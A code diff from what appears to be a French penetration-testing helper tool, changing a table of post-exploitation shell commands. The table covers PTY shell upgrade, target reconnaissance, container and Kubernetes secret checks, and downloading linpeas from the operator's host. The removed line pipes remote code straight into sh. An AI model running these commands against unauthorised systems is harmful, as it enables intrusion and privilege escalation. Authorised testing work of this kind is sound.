@@ -205,8 +205,9 @@ function shellCommands() {
     ["PTY script", "script -qc /bin/bash /dev/null", "Si python3 n'est pas sur la cible"],
     ["2. TERM + taille", `export TERM=xterm-256color SHELL=/bin/bash; stty rows ${rows} cols ${cols}`, "Couleurs, clear, nano/vim à la bonne taille (après le PTY)"],
     ["Qui suis-je", "id; hostname; uname -a; (ip -br a || ifconfig) 2>/dev/null; sudo -n -l 2>/dev/null", "Utilisateur, groupes, noyau, réseau, sudo sans mot de passe"],
-    ["linpeas", `(curl -s ${base}/linpeas.sh || wget -qO- ${base}/linpeas.sh) | sh`,
-      `Télécharge linpeas depuis « Servir linpeas/winpeas » (${base}) et le lance ; filtre ensuite avec Importants`],
+    ["linpeas", `(curl -fso /tmp/linpeas.sh ${base}/linpeas.sh || wget -qO /tmp/linpeas.sh ${base}/linpeas.sh) && chmod +x /tmp/linpeas.sh`
+      + ` && echo '[+] pret, a lancer : /tmp/linpeas.sh' || echo '[!] echec du telechargement : ${base}/linpeas.sh'`,
+      `Télécharge linpeas dans /tmp depuis « Servir linpeas/winpeas » (${base}) et le rend exécutable, sans le lancer. Tape ensuite /tmp/linpeas.sh (ou sh /tmp/linpeas.sh si /tmp est monté noexec), puis filtre avec Importants`],
     ["Conteneur ?", "ls -la /.dockerenv 2>/dev/null; grep -qaE 'docker|kubepods|containerd' /proc/1/cgroup && echo '[!] dans un conteneur'; "
       + "ls -la /var/run/docker.sock /run/containerd/containerd.sock 2>/dev/null; ls /var/run/secrets/kubernetes.io/serviceaccount 2>/dev/null && echo '[!] pod Kubernetes'; "
       + "capsh --print 2>/dev/null | grep -i current; env | grep -i kube",
